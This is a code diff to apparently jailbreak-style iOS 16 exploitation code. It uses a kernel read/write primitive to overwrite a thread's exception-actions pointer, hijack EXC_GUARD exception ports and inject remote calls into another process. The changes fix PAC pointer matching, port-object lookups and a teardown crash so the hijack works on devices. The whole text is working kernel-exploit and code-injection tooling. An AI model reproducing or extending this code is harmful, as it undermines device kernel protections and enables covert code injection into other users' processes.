@@ -581,10 +581,14 @@ static struct {
 } g_rc16_exception_actions_restore[8];
 static int g_rc16_exception_actions_restore_count = 0;
 
+// fix17: on iOS 16.6 the kernel PAC-signs ipc_port pointers stored in
+// exception actions (upper bits [63:38]); xpaci only strips bits [63:56] and
+// cannot reconcile that with the raw port pointer. lara's nativestrip —
+// compare the low 39 VA bits — is the device-proven comparator.
 static bool rc16_ptr_matches(uint64_t lhs, uint64_t rhs) {
     if (lhs == rhs) return true;
     if (!lhs || !rhs) return false;
-    return __xpaci(lhs) == __xpaci(rhs);
+    return (lhs & 0x7FFFFFFFFFULL) == (rhs & 0x7FFFFFFFFFULL);
 }
 
 static bool rc16_find_ptr_match(const void *buffer, size_t size, uint64_t needle,
@@ -658,16 +662,30 @@ static bool rc16_verify_exception_actions(uint64_t thread, mach_port_t exception
     uint64_t tro = thread_get_t_tro(thread);
     uint64_t actions = tro ? kread64(tro + RC16_OFF_THREAD_RO_EXC_ACTIONS) : 0;
     uint64_t guardAction = actions + (RC16_EXC_GUARD_INDEX * RC16_EXCEPTION_ACTION_SIZE);
-    uint64_t expectedPort = task_get_ipc_port_kobject(task_self(), exceptionPort);
+    // fix17: plain mach_port_allocate'd exception ports have ip_kobject == 0,
+    // so the kobject lookup always returned 0 and the verify NEVER passed —
+    // even when the swapped thread_set_exception_ports had installed a fresh,
+    // correctly-populated actions array (behavior/flavor already matched).
+    // The correct expected value is the port's ipc_port pointer (lara's
+    // rc_task_get_ipc_port_object). Secondary reference: the dummy thread's
+    // EXC_GUARD slot, populated by the userspace shared-actions call.
+    uint64_t expectedPort = task_get_ipc_port_object(task_self(), exceptionPort);
     uint64_t port = actions ? kread64(guardAction + RC16_EXCEPTION_ACTION_PORT) : 0;
     uint32_t behavior = actions ? kread32(guardAction + RC16_EXCEPTION_ACTION_BEHAVIOR) : 0;
     uint32_t flavor = actions ? kread32(guardAction + RC16_EXCEPTION_ACTION_FLAVOR) : 0;
-    bool ok = actions &&
-              rc16_ptr_matches(port, expectedPort) &&
+    uint64_t dummyPortSlot = 0;
+    if (g_RC_dummyThreadTro && is_kaddr_valid(g_RC_dummyThreadTro)) {
+        dummyPortSlot = kread64(g_RC_dummyThreadTro + RC16_OFF_THREAD_RO_EXC_ACTIONS +
+                                (RC16_EXC_GUARD_INDEX * RC16_EXCEPTION_ACTION_SIZE) +
+                                RC16_EXCEPTION_ACTION_PORT);
+    }
+    bool portOk = rc16_ptr_matches(port, expectedPort) ||
+                  (dummyPortSlot && rc16_ptr_matches(port, dummyPortSlot));
+    bool ok = actions && portOk &&
               behavior == (EXCEPTION_STATE | MACH_EXCEPTION_CODES) &&
               flavor == ARM_THREAD_STATE64;
-    printf("[rc16] verify exc-actions %s: thread=%#llx tro=%#llx actions=%#llx port=%#llx expected=%#llx behavior=%#x flavor=%#x ok=%d\n",
-           stage, thread, tro, actions, port, expectedPort, behavior, flavor, ok);
+    printf("[rc16] verify exc-actions %s: thread=%#llx tro=%#llx actions=%#llx port=%#llx expected=%#llx dummy=%#llx behavior=%#x flavor=%#x ok=%d\n",
+           stage, thread, tro, actions, port, expectedPort, dummyPortSlot, behavior, flavor, ok);
     return ok;
 }
 
@@ -688,11 +706,20 @@ static bool rc16_install_shared_dummy_exception_actions(uint64_t thread, mach_po
     rc16_remember_exception_actions(targetTro, targetOldActions);
     uint64_t writeAddr = targetTro + RC16_OFF_THREAD_RO_EXC_ACTIONS;
     bool wrote = rc16_write64_in_zone_block(writeAddr, dummyActions);
-    return wrote && rc16_ptr_matches(kread64(writeAddr), dummyActions);
+    bool applied = wrote && rc16_ptr_matches(kread64(writeAddr), dummyActions);
+    // fix17: while the transplant is live the target's exc_actions pointer
+    // aliases the dummy's array — clearing the dummy's exception ports would
+    // zero the target's EXC_GUARD slot and turn the next inject into an
+    // unhandled-exception crash. Teardown must skip the clear in this case.
+    g_rc16_shared_transplant_applied = applied;
+    return applied;
 }
+
+static bool g_rc16_shared_transplant_applied = false;
 
 bool set_exception_port_on_thread_ios16(mach_port_t exceptionPort, uint64_t currThread, bool useMigFilterBypass) {
     bool success = false;
+    g_rc16_shared_transplant_applied = false;
 
     void *thread_set_exception_ports_addr = dlsym(RTLD_DEFAULT, "thread_set_exception_ports");
     void *pthread_exit_addr = dlsym(RTLD_DEFAULT, "pthread_exit");
@@ -845,8 +872,15 @@ bool set_exception_port_on_thread_ios16(mach_port_t exceptionPort, uint64_t curr
     }
     printf("[rc16] helper cleanup kstack=%#llx success=%d\n", helperKstack, success);
 
-    thread_set_exception_ports(g_RC_dummyThreadMach, 0, exceptionPort,
-                               EXCEPTION_STATE | MACH_EXCEPTION_CODES, ARM_THREAD_STATE64);
+    // fix17: only clear the dummy's ports when its actions array is NOT
+    // aliased by the target (thread_set_exception_ports with mask 0 zeroes
+    // the shared array entries, blanking the target's EXC_GUARD slot).
+    if (!g_rc16_shared_transplant_applied) {
+        thread_set_exception_ports(g_RC_dummyThreadMach, 0, exceptionPort,
+                                   EXCEPTION_STATE | MACH_EXCEPTION_CODES, ARM_THREAD_STATE64);
+    } else {
+        printf("[rc16] skip dummy port clear (actions array shared with target)\n");
+    }
 
     if (useMigFilterBypass) usleep(100000);
     return success;
@@ -1727,10 +1761,12 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     EXC_GUARD_ENCODE_FLAVOR(guardCode, kGUARD_EXC_INVALID_RIGHT);
     EXC_GUARD_ENCODE_TARGET(guardCode, 0xf503ULL);  // ??? what is 0xf503 value meaning?
 
-    uint64_t firstPortAddr = task_get_ipc_port_kobject(selfTask, firstExceptionPort);
-    uint64_t secondPortAddr = task_get_ipc_port_kobject(selfTask, secondExceptionPort);
+    // fix17: exception ports are plain receive rights — ip_kobject is 0 for
+    // them; lara uses the port OBJECT address (ipc_port) as the reference.
+    uint64_t firstPortAddr = task_get_ipc_port_object(selfTask, firstExceptionPort);
+    uint64_t secondPortAddr = task_get_ipc_port_object(selfTask, secondExceptionPort);
     if (!firstPortAddr || !secondPortAddr)
-        RC_DEBUG("[%s:%d] exception port kobjects first=%#llx second=%#llx (receive ports may have no kobject)\n",
+        RC_DEBUG("[%s:%d] exception port objects first=%#llx second=%#llx\n",
                  __FUNCTION__, __LINE__, firstPortAddr, secondPortAddr);
 
     pthread_t dummyThread = NULL;
